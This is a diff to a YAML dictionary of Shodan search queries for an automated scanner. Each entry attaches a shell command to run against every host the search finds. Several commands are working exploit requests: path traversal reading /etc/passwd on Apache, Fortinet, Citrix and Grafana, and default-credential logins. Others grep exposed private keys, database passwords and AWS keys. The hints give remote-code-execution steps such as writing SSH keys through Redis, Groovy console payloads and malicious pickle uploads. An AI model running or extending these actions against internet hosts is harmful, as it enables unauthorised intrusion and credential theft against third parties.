@@ -1,33 +1,17 @@
 # ----------------------------
-# SHODAN PATTERNS DICTIONARY
+# SHODAN PATTERNS DICTIONARY — ADVANCED EDITION
 # ----------------------------
+# Rules:
+# - dork: exact Shodan query (NO URL encoding — aiohttp handles that)
+# - severity: Critical / High / Medium / Low
+# - description: what the finding represents
+# - hint: what to investigate next
+# - tags: for filtering and reporting
+# - action: shell command using {host} or {ip} placeholders
 
-# This dictionary defines categories of security findings we can detect using Shodan dorks.
-# Each category (e.g., info_disclosure, exposed_services, domain_takeover, default_credentials) contains:
-#   - dork: Shodan search query string
-#           Examples: 'port:2375 product:"docker"', 'http.title:"Index of /"'
-#           Rule: make it specific enough to find potential targets, avoid too broad searches.
-#   - severity: risk level for detected target (Low, Medium, High, Critical)
-#           Rule: assign accurately based on potential impact.
-#   - description: brief explanation of what the finding means.
-#   - hint: guidance on what to do if the dork returns results.
-#   - tags: list of relevant keywords for filtering or reporting.
-#   - action: command to further test/exploit the finding (curl, nuclei, hydra, docker, etc.)
-#           Rule: should be executable automatically or with minor modification.
-#           Use {host} or {ip} placeholders which will be replaced with Shodan results.
-#           Use raw strings r'' to avoid escape issues with paths or special characters.
-
-# NEW PATTERN RULES / BEST PRACTICES
-# 1. Use precise dorks to reduce false positives.
-# 2. Include only actionable results in 'action' field.
-# 3. Tags help categorize automated findings for reporting and filtering.
-# 4. Keep severity accurate — e.g., exposing Docker API is Critical, Swagger UI is Low/Medium.
-# 5. Always test new dorks manually before adding them to the dictionary.
-# 6. Add new categories for emerging services or vulnerabilities (e.g., "exploitable_servers", "outdated_services").
-# 7. Use r'' raw strings for dorks containing special characters.
-# 8. Avoid overlapping dorks unless they provide distinct information (e.g., separate WordPress config from general PHP leaks).
-# 9. Keep actions lightweight if they will run at scale (avoid long-running or destructive commands).
-
+# ══════════════════════════════════════════════════════════════
+#  INFO DISCLOSURE
+# ══════════════════════════════════════════════════════════════
 info_disclosure:
   - dork: 'http.title:"Index of /" http.html:".pem"'
     severity: "High"
@@ -52,163 +36,544 @@ info_disclosure:
 
   - dork: '"X-Debug-Token-Link" port:443'
     severity: "Medium"
-    description: "Symfony Profiler / PHP Debugging enabled."
-    hint: "Access debug token link to view environment variables."
-    tags: ["php", "debug"]
+    description: "Symfony Profiler / PHP debug mode enabled in production."
+    hint: "Access debug token link to view env vars, request/response data."
+    tags: ["php", "debug", "symfony"]
     action: "curl -skI {host} | grep -i 'X-Debug-Token-Link' || true"
 
   - dork: 'http.favicon.hash:116323821'
     severity: "Medium"
     description: "Confluence instance detected via favicon hash."
-    hint: "Check for known RCEs like CVE-2023-22515."
-    tags: ["atlassian", "confluence"]
+    hint: "Check for CVE-2023-22515 (privilege escalation) and CVE-2022-26134 (RCE)."
+    tags: ["atlassian", "confluence", "rce"]
     action: "curl -skI {host} | grep -i 'X-Confluence' || true"
 
+  - dork: 'http.html:"Index of /" http.html:"api_key"'
+    severity: "High"
+    description: "Open directory exposing API keys."
+    hint: "Download exposed files and extract API keys."
+    tags: ["api", "leak", "recon"]
+    action: "curl -skL {host}/ | grep -i 'api_key' || true"
 
+  - dork: '"Authorization: Bearer" "200 OK"'
+    severity: "High"
+    description: "Bearer token leaked in HTTP response body."
+    hint: "Capture the token and replay against the API."
+    tags: ["auth", "token", "leak"]
+    action: "curl -skL {host} | grep -i 'authorization' || true"
+
+  - dork: 'http.html:"-----BEGIN PRIVATE KEY-----"'
+    severity: "Critical"
+    description: "Private key directly exposed in HTTP response."
+    hint: "Download and verify if key matches any SSL cert on the domain."
+    tags: ["crypto", "privkey", "critical"]
+    action: "curl -skL {host} | grep -A5 'BEGIN PRIVATE KEY' || true"
+
+  - dork: 'http.html:".git" http.title:"Index of /"'
+    severity: "High"
+    description: "Exposed .git directory — source code recoverable."
+    hint: "Run git-dumper or GitTools to recover source code."
+    tags: ["git", "source-code", "recon"]
+    action: "curl -skL {host}/.git/HEAD || true"
+
+  - dork: 'http.html:"DB_PASSWORD" http.html:"DB_USER"'
+    severity: "Critical"
+    description: "Database credentials exposed in HTML response."
+    hint: "Grab credentials and attempt DB connection."
+    tags: ["db", "credentials", "leak"]
+    action: "curl -skL {host} | grep -E 'DB_PASSWORD|DB_USER' || true"
+
+  - dork: 'http.html:"AWS_ACCESS_KEY_ID"'
+    severity: "Critical"
+    description: "AWS access key ID exposed in HTTP response."
+    hint: "Check accompanying SECRET_ACCESS_KEY and run aws sts get-caller-identity."
+    tags: ["aws", "cloud", "credentials"]
+    action: "curl -skL {host} | grep -i 'AWS_ACCESS_KEY' || true"
+
+  - dork: '"config.php" http.title:"Index of /"'
+    severity: "High"
+    description: "PHP config file exposed in open directory."
+    hint: "Download config.php and extract database credentials."
+    tags: ["php", "config", "leak"]
+    action: "curl -skL {host}/config.php | grep -E 'password|pass|db' || true"
+
+  - dork: 'http.html:"Stack trace:" http.html:"PHP Fatal error"'
+    severity: "Medium"
+    description: "PHP verbose error with stack trace exposed."
+    hint: "Analyze stack trace for file paths, class names, internal logic."
+    tags: ["php", "debug", "error"]
+    action: "curl -skL {host} | grep -i 'fatal error' || true"
+
+  - dork: 'http.html:"laravel" http.html:"APP_KEY"'
+    severity: "Critical"
+    description: "Laravel APP_KEY exposed — allows RCE via cookie deserialization."
+    hint: "Use phpggc + laravel chain to forge malicious cookie."
+    tags: ["laravel", "rce", "php"]
+    action: "curl -skL {host} | grep -i 'APP_KEY' || true"
+
+  - dork: '"ENC[AES256" "ansible_password"'
+    severity: "High"
+    description: "Ansible vault secrets exposed."
+    hint: "Use ansible-vault decrypt with weak/known password."
+    tags: ["ansible", "devops", "credentials"]
+    action: "curl -skL {host} | grep -i 'ansible' || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  EXPOSED SERVICES
+# ══════════════════════════════════════════════════════════════
 exposed_services:
   - dork: 'port:2375 product:"docker"'
     severity: "Critical"
-    description: "Exposed Docker Remote API."
-    hint: "Attempt to list containers via Docker API."
+    description: "Exposed Docker Remote API — unauthenticated RCE."
+    hint: "List containers, create privileged container, escape to host."
     tags: ["docker", "rce", "cloud"]
     action: "curl -s http://{ip}:2375/containers/json || true"
 
+  - dork: 'port:2376 product:"docker"'
+    severity: "High"
+    description: "Docker TLS API exposed — check for weak cert validation."
+    hint: "Try connection without client cert to check mTLS enforcement."
+    tags: ["docker", "tls", "cloud"]
+    action: "curl -sk https://{ip}:2376/containers/json || true"
+
   - dork: 'Jenkins Unrestricted Dashboard'
     severity: "Critical"
-    description: "Unauthenticated Jenkins dashboard."
-    hint: "Check if script console is exposed."
-    tags: ["jenkins", "ci-cd"]
+    description: "Unauthenticated Jenkins dashboard — Groovy script console RCE."
+    hint: "POST to /script with groovy payload for RCE."
+    tags: ["jenkins", "ci-cd", "rce"]
     action: "curl -skL {host}/script | head -n 20 || true"
 
-  - dork: '"MongoDB Server Information { \"metrics\":\"'
+  - dork: '"MongoDB Server Information { \"metrics\":\""'
     severity: "High"
-    description: "Potential unauthenticated MongoDB access."
-    hint: "Check if MongoDB responds without authentication."
-    tags: ["database", "nosql"]
+    description: "Unauthenticated MongoDB responding on default port."
+    hint: "Run listDatabases command without auth."
+    tags: ["database", "nosql", "mongodb"]
     action: "echo '{\"listDatabases\":1}' | nc -w3 {ip} 27017 || true"
 
-  - dork: 'ssl%3A%22fortinet%22 title%3A%22SSL+VPN+Service%22'
+  - dork: 'port:27017 product:"MongoDB"'
+    severity: "Critical"
+    description: "MongoDB exposed on default port — likely no auth."
+    hint: "Connect via mongo shell: mongo --host {ip} --port 27017"
+    tags: ["mongodb", "database", "nosql"]
+    action: "curl -s http://{ip}:27017 || true"
+
+  - dork: 'ssl:"fortinet" http.title:"SSL VPN Service"'
     severity: "High"
-    description: "Fortinet SSL VPN portal."
-    hint: "Check for path traversal CVE-2018-13379."
-    tags: ["vpn", "fortinet", "gateway"]
-    action: "curl -sk {host}/remote/login | grep -i 'fortinet' || true"
+    description: "Fortinet SSL VPN portal — CVE-2018-13379 path traversal."
+    hint: "Test path: /remote/fgt_lang?lang=/../../../etc/passwd"
+    tags: ["vpn", "fortinet", "gateway", "cve"]
+    action: "curl -sk {host}/remote/fgt_lang?lang=/../etc/passwd | head || true"
 
-
-domain_takeover:
-  - dork: 'http.html:"There isn''t a GitHub Pages site here."'
+  - dork: 'port:23 telnet'
     severity: "High"
-    description: "Potential GitHub Pages subdomain takeover."
-    hint: "Verify if the CNAME record is dangling."
-    tags: ["dns", "takeover"]
-    action: "curl -skL {host} | grep -i 'github pages site here' || true"
+    description: "Telnet service exposed — cleartext protocol."
+    hint: "Banner grab and attempt default credentials."
+    tags: ["telnet", "network", "cleartext"]
+    action: "echo '' | nc -w3 {ip} 23 | head || true"
 
-  - dork: 'http.html:"The specified bucket does not exist"'
+  - dork: 'port:445 product:"Samba"'
     severity: "High"
-    description: "AWS S3 bucket takeover candidate."
-    hint: "Check if bucket exists without authentication."
-    tags: ["aws", "s3", "cloud"]
-    action: "curl -skL https://{host} | grep -i 'bucket does not exist' || true"
+    description: "Samba SMB exposed — check for EternalBlue / authentication bypass."
+    hint: "Run smbclient -L //{ip} -N to list shares."
+    tags: ["smb", "samba", "network"]
+    action: "smbclient -L //{ip} -N 2>/dev/null | head || true"
+
+  - dork: '"220 ProFTPD 1.3.5"'
+    severity: "Critical"
+    description: "ProFTPD 1.3.5 — CVE-2015-3306 mod_copy RCE."
+    hint: "Use SITE CPFR/CPTO to copy files and achieve RCE."
+    tags: ["ftp", "cve", "rce", "proftpd"]
+    action: "echo 'QUIT' | nc -w3 {ip} 21 || true"
+
+  - dork: 'port:5900 RFB'
+    severity: "High"
+    description: "VNC service exposed — may have weak/no authentication."
+    hint: "Use vncviewer or hydra to test default passwords."
+    tags: ["vnc", "rdp", "remote-access"]
+    action: "echo '' | nc -w3 {ip} 5900 | head || true"
+
+  - dork: 'port:3389 os:"Windows" product:"Remote Desktop Protocol"'
+    severity: "High"
+    description: "Windows RDP exposed to internet — bruteforce / BlueKeep risk."
+    hint: "Check for CVE-2019-0708 (BlueKeep) and test default creds."
+    tags: ["rdp", "windows", "remote-access"]
+    action: "nmap -p3389 --script rdp-vuln-ms12-020 {ip} 2>/dev/null | head || true"
+
+  - dork: 'product:"Kubernetes" port:10250'
+    severity: "Critical"
+    description: "Kubernetes kubelet API exposed — may allow pod exec without auth."
+    hint: "GET /pods to list pods, then use exec API for container RCE."
+    tags: ["kubernetes", "k8s", "cloud", "rce"]
+    action: "curl -sk https://{ip}:10250/pods | python3 -m json.tool 2>/dev/null | head -50 || true"
+
+  - dork: 'port:10255 product:"Kubernetes"'
+    severity: "High"
+    description: "Kubernetes read-only kubelet port exposed."
+    hint: "List pods and gather cluster intelligence."
+    tags: ["kubernetes", "k8s", "recon"]
+    action: "curl -s http://{ip}:10255/pods | python3 -m json.tool 2>/dev/null | head -50 || true"
+
+  - dork: 'port:8500 product:"Consul"'
+    severity: "Critical"
+    description: "HashiCorp Consul HTTP API exposed — can register malicious services for RCE."
+    hint: "Register a service with a malicious health check command."
+    tags: ["consul", "hashicorp", "rce", "cloud"]
+    action: "curl -s http://{ip}:8500/v1/catalog/services | python3 -m json.tool | head || true"
+
+  - dork: 'port:8200 product:"Vault"'
+    severity: "Critical"
+    description: "HashiCorp Vault exposed — check for unsealed state and secret access."
+    hint: "GET /v1/sys/health to check seal status, then enumerate secrets."
+    tags: ["vault", "hashicorp", "secrets"]
+    action: "curl -s http://{ip}:8200/v1/sys/health | python3 -m json.tool || true"
+
+  - dork: 'port:4001 product:"etcd"'
+    severity: "Critical"
+    description: "etcd key-value store exposed — contains Kubernetes secrets."
+    hint: "Use /v2/keys or etcdctl to dump all cluster secrets."
+    tags: ["etcd", "kubernetes", "secrets"]
+    action: "curl -s http://{ip}:4001/v2/keys/ | python3 -m json.tool | head -50 || true"
+
+  - dork: 'port:9090 product:"Prometheus"'
+    severity: "Medium"
+    description: "Prometheus metrics server exposed — leaks internal topology."
+    hint: "Check /metrics and /api/v1/targets for internal hosts/services."
+    tags: ["prometheus", "monitoring", "recon"]
+    action: "curl -s http://{ip}:9090/api/v1/targets | python3 -m json.tool | head -50 || true"
+
+  - dork: 'product:"Apache Kafka" port:9092'
+    severity: "High"
+    description: "Apache Kafka broker exposed — may allow message reading/injection."
+    hint: "List topics and consume messages with kcat."
+    tags: ["kafka", "messaging", "data"]
+    action: "echo '' | nc -w3 {ip} 9092 | head || true"
+
+  - dork: 'port:4848 product:"GlassFish"'
+    severity: "High"
+    description: "GlassFish admin console exposed."
+    hint: "Test default admin:admin credentials."
+    tags: ["glassfish", "java", "admin"]
+    action: "curl -skL http://{ip}:4848 | grep -i 'glassfish' || true"
+
+  - dork: 'port:7000 product:"Apache Cassandra"'
+    severity: "High"
+    description: "Cassandra database inter-node port exposed."
+    hint: "Connect with cqlsh and dump keyspaces."
+    tags: ["cassandra", "database", "nosql"]
+    action: "echo '' | nc -w3 {ip} 9042 | head || true"
 
 
+# ══════════════════════════════════════════════════════════════
+#  OUTDATED & CVE-MAPPED SOFTWARE
+# ══════════════════════════════════════════════════════════════
+outdated_software:
+  - dork: 'product:"Apache httpd" version:"2.4.49"'
+    severity: "Critical"
+    description: "Apache 2.4.49 — CVE-2021-41773 Path Traversal / RCE."
+    hint: "Test: curl -s {host}/cgi-bin/.%2e/%2e%2e/etc/passwd"
+    tags: ["apache", "cve", "rce", "path-traversal"]
+    action: "curl -sk {host}/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd | head -n 5 || true"
+
+  - dork: 'product:"Apache httpd" version:"2.4.50"'
+    severity: "Critical"
+    description: "Apache 2.4.50 — CVE-2021-42013 Path Traversal bypass."
+    hint: "Test: curl {host}/cgi-bin/%%32%65%%32%65/etc/passwd"
+    tags: ["apache", "cve", "rce"]
+    action: "curl -sk {host}/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/etc/passwd | head || true"
+
+  - dork: 'product:"OpenSSL" version:"1.0.1"'
+    severity: "Critical"
+    description: "OpenSSL 1.0.1 — Heartbleed CVE-2014-0160."
+    hint: "Use heartbleed PoC to dump server memory."
+    tags: ["openssl", "heartbleed", "crypto"]
+    action: "nmap -p443 --script ssl-heartbleed {ip} 2>/dev/null | head || true"
+
+  - dork: 'product:"nginx" version:"1.3."'
+    severity: "Medium"
+    description: "Outdated nginx — check for known vulnerabilities."
+    hint: "Identify exact version and cross-reference NVD."
+    tags: ["nginx", "outdated"]
+    action: "curl -skI {host} | grep -i 'server:' || true"
+
+  - dork: '"X-Powered-By: PHP/5"'
+    severity: "High"
+    description: "PHP 5.x detected — end-of-life, no security patches since 2019."
+    hint: "Test for object injection, ancient RCE chains, and known CVEs."
+    tags: ["php", "eol", "outdated"]
+    action: "curl -skI {host} | grep -i 'php' || true"
+
+  - dork: '"X-Powered-By: PHP/7.0"'
+    severity: "Medium"
+    description: "PHP 7.0 detected — EOL since January 2019."
+    hint: "Test for deserialization and format string vulnerabilities."
+    tags: ["php", "eol", "outdated"]
+    action: "curl -skI {host} | grep -i 'php' || true"
+
+  - dork: 'product:"Exchange httpd"'
+    severity: "Critical"
+    description: "Microsoft Exchange exposed — ProxyLogon/ProxyShell vectors."
+    hint: "Test CVE-2021-26855 (SSRF) and CVE-2021-34473 (path confusion RCE)."
+    tags: ["exchange", "microsoft", "rce", "cve"]
+    action: "curl -skL {host}/autodiscover/autodiscover.json | head || true"
+
+  - dork: '"Drupal" "X-Generator: Drupal 7"'
+    severity: "Critical"
+    description: "Drupal 7 detected — Drupalgeddon2 CVE-2018-7600 RCE."
+    hint: "Use drupalgeddon2 exploit to achieve unauthenticated RCE."
+    tags: ["drupal", "cms", "rce", "cve"]
+    action: "curl -skL {host}/?q=user/password | grep -i 'drupal' || true"
+
+  - dork: 'http.component:"WordPress" http.html:"wp-login"'
+    severity: "Medium"
+    description: "WordPress login page exposed."
+    hint: "Run wpscan for plugin/theme CVEs and bruteforce xmlrpc."
+    tags: ["wordpress", "cms", "bruteforce"]
+    action: "curl -skL {host}/wp-login.php | grep -i 'wordpress' || true"
+
+  - dork: '"Joomla!" http.title:"Administration"'
+    severity: "High"
+    description: "Joomla admin login panel exposed."
+    hint: "Bruteforce or test version-specific RCE CVEs."
+    tags: ["joomla", "cms", "admin"]
+    action: "curl -skL {host}/administrator | grep -i 'joomla' || true"
+
+  - dork: 'product:"VMware ESXi"'
+    severity: "Critical"
+    description: "VMware ESXi hypervisor exposed — CVE-2021-21985, CVE-2022-21999."
+    hint: "Check HTTPS mgmt port for authentication bypass or heap overflow."
+    tags: ["vmware", "esxi", "hypervisor", "cve"]
+    action: "curl -skL https://{ip}/ui/ | grep -i 'vmware' || true"
+
+  - dork: 'product:"Citrix NetScaler"'
+    severity: "Critical"
+    description: "Citrix ADC/NetScaler — CVE-2019-19781 directory traversal RCE."
+    hint: "Test: /vpn/../vpns/cfg/smb.conf traversal path."
+    tags: ["citrix", "vpn", "rce", "cve"]
+    action: "curl -sk {host}/vpn/../vpns/cfg/smb.conf | head || true"
+
+  - dork: '"Server: Apache/2.2"'
+    severity: "High"
+    description: "Apache 2.2.x — EOL with multiple unfixed vulnerabilities."
+    hint: "Check for mod_cgi, ShellShock exposure, and misconfigured handlers."
+    tags: ["apache", "eol", "outdated"]
+    action: "curl -skI {host} | grep -i 'server' || true"
+
+  - dork: 'http.favicon.hash:-1252041599'
+    severity: "Critical"
+    description: "GitLab instance detected via favicon hash."
+    hint: "Check version for CVE-2021-22205 (RCE) and account enumerability."
+    tags: ["gitlab", "devops", "rce"]
+    action: "curl -skL {host}/api/v4/version | python3 -m json.tool || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  EXPLOITABLE SERVICES
+# ══════════════════════════════════════════════════════════════
+exploitable_services:
+  - dork: 'port:9200 product:"ElasticSearch"'
+    severity: "Critical"
+    description: "Open Elasticsearch — unauthenticated data access and potential RCE."
+    hint: "List all indices and dump with _search API."
+    tags: ["elastic", "database", "cloud"]
+    action: "curl -s http://{ip}:9200/_cat/indices?v || true"
+
+  - dork: 'port:6379 product:"Redis key-value store"'
+    severity: "Critical"
+    description: "Redis exposed — unauthenticated access, potential RCE via cron/ssh."
+    hint: "Use redis-cli to write SSH keys or cron jobs."
+    tags: ["redis", "rce", "database"]
+    action: "echo INFO | nc -w3 {ip} 6379 || true"
+
+  - dork: 'port:11211 product:"Memcached"'
+    severity: "High"
+    description: "Exposed Memcached — cache poisoning and data extraction."
+    hint: "Run stats command and dump keys."
+    tags: ["memcached", "cache"]
+    action: "echo stats | nc -w3 {ip} 11211 || true"
+
+  - dork: 'port:5601 product:"Kibana"'
+    severity: "High"
+    description: "Kibana dashboard exposed — may include Timelion/Canvas RCE."
+    hint: "Check Kibana version for CVE-2019-7609 (Timelion RCE)."
+    tags: ["kibana", "elastic", "rce"]
+    action: "curl -sk http://{ip}:5601/api/status | python3 -m json.tool | head || true"
+
+  - dork: 'port:8086 product:"InfluxDB"'
+    severity: "High"
+    description: "InfluxDB time-series database exposed — often no auth."
+    hint: "Query all databases: curl http://{ip}:8086/query?q=SHOW+DATABASES"
+    tags: ["influxdb", "database", "tsdb"]
+    action: "curl -s http://{ip}:8086/query?q=SHOW+DATABASES || true"
+
+  - dork: 'port:5984 product:"CouchDB"'
+    severity: "Critical"
+    description: "CouchDB exposed — CVE-2017-12636 RCE via config update."
+    hint: "List databases at /_all_dbs, escalate to RCE via config endpoint."
+    tags: ["couchdb", "nosql", "rce"]
+    action: "curl -s http://{ip}:5984/_all_dbs | python3 -m json.tool || true"
+
+  - dork: 'port:9042 product:"Apache Cassandra"'
+    severity: "High"
+    description: "Cassandra CQL port exposed — may allow unauthenticated queries."
+    hint: "Connect with cqlsh {ip} and DESCRIBE KEYSPACES."
+    tags: ["cassandra", "database", "nosql"]
+    action: "echo '' | nc -w3 {ip} 9042 | head || true"
+
+  - dork: 'port:1433 product:"Microsoft SQL Server"'
+    severity: "High"
+    description: "MSSQL exposed to internet — SA account bruteforce / xp_cmdshell."
+    hint: "Use sqlmap or crackmapexec to test default credentials."
+    tags: ["mssql", "database", "windows"]
+    action: "nmap -p1433 --script ms-sql-info {ip} 2>/dev/null | head || true"
+
+  - dork: 'port:5432 product:"PostgreSQL"'
+    severity: "High"
+    description: "PostgreSQL exposed to internet."
+    hint: "Test default postgres:postgres credentials. COPY TO for file read."
+    tags: ["postgresql", "database"]
+    action: "echo '' | nc -w3 {ip} 5432 | head || true"
+
+  - dork: 'port:3306 product:"MySQL"'
+    severity: "High"
+    description: "MySQL database port exposed."
+    hint: "Bruteforce root credentials and test LOAD_FILE/OUTFILE primitives."
+    tags: ["mysql", "database"]
+    action: "echo '' | nc -w3 {ip} 3306 | head || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  ADMIN PANELS
+# ══════════════════════════════════════════════════════════════
+admin_panels:
+  - dork: 'http.title:"phpMyAdmin"'
+    severity: "High"
+    description: "phpMyAdmin login panel exposed."
+    hint: "Test weak credentials and auth bypass via Blowfish secret."
+    tags: ["phpmyadmin", "database", "admin"]
+    action: "curl -skL {host} | grep -i 'phpmyadmin' || true"
+
+  - dork: 'http.title:"Grafana"'
+    severity: "High"
+    description: "Grafana dashboard exposed — CVE-2021-43798 path traversal."
+    hint: "Test CVE-2021-43798: /public/plugins/alertlist/../../../etc/passwd"
+    tags: ["grafana", "dashboard", "cve"]
+    action: "curl -sk http://{ip}:3000/public/plugins/alertlist/../../../etc/passwd | head || true"
+
+  - dork: 'http.title:"RabbitMQ Management"'
+    severity: "High"
+    description: "RabbitMQ management interface — default guest:guest credentials."
+    hint: "Login with guest:guest and inspect queues for sensitive messages."
+    tags: ["rabbitmq", "message-broker", "creds"]
+    action: "curl -sk http://{ip}:15672/api/overview -u guest:guest | python3 -m json.tool | head || true"
+
+  - dork: 'http.title:"Portainer"'
+    severity: "Critical"
+    description: "Portainer Docker UI exposed — container management RCE."
+    hint: "Login with admin:admin or test default credentials."
+    tags: ["portainer", "docker", "admin", "rce"]
+    action: "curl -skL {host}/api/status | python3 -m json.tool || true"
+
+  - dork: 'http.title:"Traefik"'
+    severity: "Medium"
+    description: "Traefik reverse proxy dashboard exposed."
+    hint: "Inspect routes and backends for internal service discovery."
+    tags: ["traefik", "proxy", "recon"]
+    action: "curl -skL {host}/api/rawdata | python3 -m json.tool | head -50 || true"
+
+  - dork: 'http.title:"Netdata" http.html:"netdata"'
+    severity: "Medium"
+    description: "Netdata monitoring agent exposed — leaks system metrics and topology."
+    hint: "Browse /api/v1/info for hostname, OS, and installed services."
+    tags: ["netdata", "monitoring", "recon"]
+    action: "curl -skL {host}/api/v1/info | python3 -m json.tool | head || true"
+
+  - dork: 'http.title:"Airflow"'
+    severity: "Critical"
+    description: "Apache Airflow UI exposed — DAG execution = RCE."
+    hint: "Create a DAG with BashOperator to run arbitrary commands."
+    tags: ["airflow", "data-pipeline", "rce"]
+    action: "curl -skL {host}/api/v1/dags | python3 -m json.tool | head || true"
+
+  - dork: 'http.title:"Jupyter"'
+    severity: "Critical"
+    description: "Jupyter Notebook exposed — direct Python execution = RCE."
+    hint: "Open /terminals/1 and run OS commands via Python kernel."
+    tags: ["jupyter", "rce", "python"]
+    action: "curl -skL {host}/api/kernels | python3 -m json.tool | head || true"
+
+  - dork: 'http.title:"MLflow"'
+    severity: "High"
+    description: "MLflow tracking server exposed — model upload = RCE via pickle."
+    hint: "Upload malicious pickle model to achieve RCE on inference."
+    tags: ["mlflow", "ml", "rce", "pickle"]
+    action: "curl -skL {host}/api/2.0/mlflow/experiments/list | python3 -m json.tool | head || true"
+
+  - dork: 'http.title:"Hadoop" http.html:"NameNode"'
+    severity: "High"
+    description: "Hadoop NameNode UI exposed — lists HDFS file system."
+    hint: "Browse HDFS via WebHDFS REST API for sensitive data."
+    tags: ["hadoop", "hdfs", "bigdata"]
+    action: "curl -skL http://{ip}:50070/webhdfs/v1/?op=LISTSTATUS | python3 -m json.tool | head || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  DEFAULT CREDENTIALS
+# ══════════════════════════════════════════════════════════════
 default_credentials:
   - dork: '"admin/1234"'
     severity: "Critical"
-    description: "Default credentials pattern detected."
-    hint: "Attempt login with admin:1234."
+    description: "Default credentials pattern detected in response."
+    hint: "Attempt admin:1234 across all login forms."
     tags: ["auth", "default-pw"]
     action: "curl -skL {host}/admin | grep -i 'login' || true"
 
   - dork: 'ftpd Anonymous user logged in'
     severity: "Medium"
     description: "Anonymous FTP access enabled."
-    hint: "FTP allows anonymous login."
+    hint: "Browse FTP without credentials."
     tags: ["ftp", "auth"]
     action: "echo QUIT | nc -w3 {ip} 21 || true"
 
-outdated_software:
-  - dork: 'product:"Apache httpd" version:"2.4.49"'
+  - dork: '"authentication disabled" "RFB 003.008"'
     severity: "Critical"
-    description: "Apache 2.4.49 vulnerable to Path Traversal (CVE-2021-41773)."
-    hint: "Test path traversal to read /etc/passwd."
-    tags: ["apache", "cve", "rce"]
-    action: "curl -sk {host}/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd | head -n 5 || true"
+    description: "VNC with no authentication (RFB protocol)."
+    hint: "Connect directly with vncviewer — no password needed."
+    tags: ["vnc", "remote-access", "no-auth"]
+    action: "echo '' | nc -w3 {ip} 5900 | head || true"
 
-  - dork: 'product:"OpenSSL" version:"1.0.1"'
-    severity: "Critical"
-    description: "OpenSSL 1.0.1 vulnerable to Heartbleed."
-    hint: "Test TLS heartbeat memory leak."
-    tags: ["openssl", "heartbleed", "crypto"]
-    action: "echo | openssl s_client -connect {ip}:443 2>/dev/null | grep -i 'openssl' || true"
+  - dork: 'http.title:"ASUS Router" "admin"'
+    severity: "High"
+    description: "ASUS router admin panel with default credentials."
+    hint: "Test admin:admin and admin:password."
+    tags: ["router", "iot", "network"]
+    action: "curl -skL {host} | grep -i 'asus' || true"
 
-  - dork: 'product:"nginx" version:"1.3."'
+  - dork: 'http.title:"MikroTik RouterOS"'
+    severity: "High"
+    description: "MikroTik router management page exposed."
+    hint: "Test default admin with empty password via /winbox or web UI."
+    tags: ["mikrotik", "router", "network"]
+    action: "curl -skL {host} | grep -i 'mikrotik' || true"
+
+  - dork: '"WWW-Authenticate: Basic" "Server: Apache-Coyote"'
     severity: "Medium"
-    description: "Outdated nginx version detected."
-    hint: "Check for known vulnerabilities affecting old nginx releases."
-    tags: ["nginx", "outdated"]
-    action: "curl -skI {host} | grep -i 'server:' || true"
+    description: "Tomcat HTTP Basic auth prompt — try tomcat:tomcat."
+    hint: "Test default Tomcat creds: tomcat:tomcat, admin:admin."
+    tags: ["tomcat", "java", "auth"]
+    action: "curl -skL -u tomcat:tomcat {host}/manager/html | head || true"
 
-
-exploitable_services:
-  - dork: 'port:9200 product:"ElasticSearch"'
+  - dork: 'http.title:"Webmin"'
     severity: "Critical"
-    description: "Open Elasticsearch instance."
-    hint: "Unauthenticated access may allow data exfiltration."
-    tags: ["elastic", "database", "cloud"]
-    action: "curl -s http://{ip}:9200/_cat/indices?v || true"
-
-  - dork: 'port:6379 product:"Redis key-value store"'
-    severity: "Critical"
-    description: "Redis instance exposed to the internet."
-    hint: "Unauthenticated Redis can lead to RCE."
-    tags: ["redis", "rce", "database"]
-    action: "echo INFO | nc -w3 {ip} 6379 || true"
-
-  - dork: 'port:11211 product:"Memcached"'
-    severity: "High"
-    description: "Exposed Memcached server."
-    hint: "Memcached may leak cached application data."
-    tags: ["memcached", "cache"]
-    action: "echo stats | nc -w3 {ip} 11211 || true"
-
-  - dork: 'port:5601 product:"Kibana"'
-    severity: "High"
-    description: "Kibana dashboard exposed."
-    hint: "Check for anonymous dashboard access."
-    tags: ["kibana", "elastic"]
-    action: "curl -sk http://{ip}:5601/api/status || true"
+    description: "Webmin admin panel exposed — CVE-2019-15107 unauthenticated RCE."
+    hint: "Test CVE-2019-15107 password change RCE exploit."
+    tags: ["webmin", "admin", "rce", "cve", "linux"]
+    action: "curl -sk {host}/password_change.cgi | head || true"
 
 
-admin_panels:
-  - dork: 'http.title:"phpMyAdmin"'
-    severity: "High"
-    description: "phpMyAdmin login panel exposed."
-    hint: "Check for weak credentials or auth bypass."
-    tags: ["phpmyadmin", "database"]
-    action: "curl -skL {host} | grep -i 'phpmyadmin' || true"
-
-  - dork: 'http.title:"Grafana"'
-    severity: "High"
-    description: "Grafana dashboard exposed."
-    hint: "Test for anonymous access."
-    tags: ["grafana", "dashboard"]
-    action: "curl -sk http://{ip}:3000/api/health || true"
-
-  - dork: 'http.title:"Kibana"'
-    severity: "High"
-    description: "Kibana management dashboard."
-    hint: "Check for open data dashboards."
-    tags: ["kibana", "dashboard"]
-    action: "curl -sk http://{ip}:5601/api/status || true"
-
-  - dork: 'http.title:"RabbitMQ Management"'
-    severity: "High"
-    description: "RabbitMQ management interface exposed."
-    hint: "Check if default credentials (guest:guest) work."
-    tags: ["rabbitmq", "message-broker"]
-    action: "curl -sk http://{ip}:15672/api/overview || true"
-
-
+# ══════════════════════════════════════════════════════════════
+#  CLOUD EXPOSURES
+# ══════════════════════════════════════════════════════════════
 cloud_exposures:
   - dork: '"storage.googleapis.com" "Index of"'
     severity: "High"
@@ -219,14 +584,141 @@ cloud_exposures:
 
   - dork: '"Azure Blob Storage" "Container"'
     severity: "High"
-    description: "Public Azure blob container."
+    description: "Public Azure blob container listing."
     hint: "Check for sensitive files in container."
-    tags: ["azure", "cloud"]
+    tags: ["azure", "cloud", "storage"]
     action: "curl -skL {host} | grep -i 'blob.core.windows.net' || true"
 
   - dork: 'http.title:"MinIO Browser"'
     severity: "Critical"
     description: "MinIO object storage console exposed."
-    hint: "Test for default credentials or anonymous access."
+    hint: "Test default minioadmin:minioadmin credentials."
     tags: ["minio", "s3", "object-storage"]
     action: "curl -sk http://{ip}:9000/minio/health/live || true"
+
